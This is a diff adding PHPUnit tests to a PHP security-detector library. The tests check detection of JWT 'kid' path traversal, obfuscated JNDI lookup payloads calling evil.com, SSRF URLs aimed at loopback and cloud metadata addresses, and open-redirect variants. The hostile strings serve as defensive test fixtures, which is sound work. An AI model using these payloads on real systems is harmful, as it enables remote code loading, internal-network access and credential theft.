@@ -12,9 +12,12 @@ use Erikwang2013\Security\Detector\AbstractRegexDetector;
 use Erikwang2013\Security\Detector\CorsDetector;
 use Erikwang2013\Security\Detector\DataLeakDetector;
 use Erikwang2013\Security\Detector\DnsRebindingDetector;
+use Erikwang2013\Security\Detector\JndiInjectionDetector;
 use Erikwang2013\Security\Detector\JwtAttackDetector;
+use Erikwang2013\Security\Detector\OpenRedirectDetector;
 use Erikwang2013\Security\Detector\PrototypePollutionDetector;
 use Erikwang2013\Security\Detector\RequestSmugglingDetector;
+use Erikwang2013\Security\Detector\SsrfDetector;
 use Erikwang2013\Security\Detector\UploadDetector;
 use Erikwang2013\Security\Detector\WebSocketDetector;
 use PHPUnit\Framework\TestCase;
@@ -200,6 +203,40 @@ class DetectorEdgeCasesTest extends TestCase
         $this->assertEmpty($result, 'HMAC JWT with a plain kid must pass');
     }
 
+    public function testJwtKidTraversalDetectedForAnyAlg(): void
+    {
+        $detector = new JwtAttackDetector();
+
+        $header = $this->b64('{"alg":"RS256","kid":"../../etc/passwd"}');
+        $result = $detector->detect(['x' => "{$header}.eyJ1c2VyIjoiYWRtaW4ifQ.sig"]);
+        $this->assertNotEmpty($result, 'kid traversal is dangerous for non-HMAC algorithms too');
+        $this->assertSame('critical', $result[0]->severity);
+
+        $header = $this->b64('{"alg":{},"kid":"../../etc/passwd"}');
+        $this->assertNotEmpty(
+            $detector->detect(['x' => "{$header}.eyJ1c2VyIjoiYWRtaW4ifQ.sig"]),
+            'kid traversal must be checked even when alg is malformed'
+        );
+    }
+
+    // ──────────────── JndiInjectionDetector ────────────────
+
+    public function testJndiObfuscatedLookupSchemesDetected(): void
+    {
+        $detector = new JndiInjectionDetector();
+
+        foreach ([
+            '${jndi:${lower:l}${lower:d}ap://evil.com/a}',
+            '${jndi:${::-l}dap://evil.com/a}',
+            '${j${lower:n}di:ldap://evil.com/a}',
+            '${${lower:j}ndi:ldap://evil.com/a}',
+        ] as $payload) {
+            $result = $detector->detect(['x' => $payload]);
+            $this->assertNotEmpty($result, "{$payload} must be flagged");
+            $this->assertSame('critical', $result[0]->severity);
+        }
+    }
+
     public function testJwtEmptySignatureDetected(): void
     {
         $detector = new JwtAttackDetector();
@@ -371,6 +408,53 @@ class DetectorEdgeCasesTest extends TestCase
         $this->assertNotEmpty($result, 'files[i][j] deep nesting must be flattened and scanned');
     }
 
+    public function testUploadHandlesNonStringNameAndDirectoryTmpPath(): void
+    {
+        $detector = new UploadDetector();
+
+        $this->assertSame([], $detector->detect(['file' => ['name' => 123, 'tmp_name' => '/nonexistent']]));
+        $this->assertSame([], $detector->detect(['file' => ['name' => 'photo.jpg', 'tmp_name' => sys_get_temp_dir()]]));
+    }
+
+    // ──────────────── SsrfDetector ────────────────
+
+    public function testSsrfDetectsEquivalentIpv6LoopbackAndMappedSpellings(): void
+    {
+        $detector = new SsrfDetector();
+
+        foreach ([
+            'http://[0:0:0:0:0:0:0:1]/',
+            'http://[::ffff:7f00:0001]/',
+            'http://[0:0:0:0:0:ffff:127.0.0.1]/',
+            'http://[::127.0.0.1]/',
+            'http://[::]/',
+        ] as $url) {
+            $this->assertNotEmpty($detector->detect(['url' => $url]), "{$url} must be flagged");
+        }
+
+        $this->assertEmpty($detector->detect(['url' => 'http://[2001:db8::1]/']), 'Public IPv6 must pass');
+    }
+
+    public function testSsrfDetectsIpv6LinkLocalAndUniqueLocal(): void
+    {
+        $detector = new SsrfDetector();
+
+        foreach (['fe80::1', 'fd00::1'] as $host) {
+            $result = $detector->detect(['url' => "http://[{$host}]/"]);
+            $this->assertNotEmpty($result, "{$host} must be flagged");
+        }
+    }
+
+    public function testSsrfDetectsProtocolRelativeInternalHosts(): void
+    {
+        $detector = new SsrfDetector();
+
+        foreach (['//localhost/admin', '//127.0.0.1/admin', '//10.0.0.5/x', '//169.254.169.254/latest'] as $url) {
+            $this->assertNotEmpty($detector->detect(['url' => $url]), "{$url} must be flagged");
+        }
+        $this->assertEmpty($detector->detect(['url' => '//example.com/path']));
+    }
+
     // ──────────────── RequestSmugglingDetector ────────────────
 
     public function testSmugglingObscuredTransferEncodingDetected(): void
@@ -453,6 +537,18 @@ class DetectorEdgeCasesTest extends TestCase
 
         $this->assertNotEmpty($result);
         $this->assertSame('medium', $result[0]->severity);
+    }
+
+    // ──────────────── OpenRedirectDetector ────────────────
+
+    public function testOpenRedirectDetectsMixedSlashesAndSchemelessHost(): void
+    {
+        $detector = new OpenRedirectDetector();
+
+        foreach (['/\\evil.com/x', '\\/evil.com/x', '\\\\evil.com/x', 'https:evil.com/x'] as $url) {
+            $this->assertNotEmpty($detector->detect(['next' => $url]), "{$url} must be flagged");
+        }
+        $this->assertEmpty($detector->detect(['next' => '/dashboard']));
     }
 
     // ──────────────── helpers ────────────────
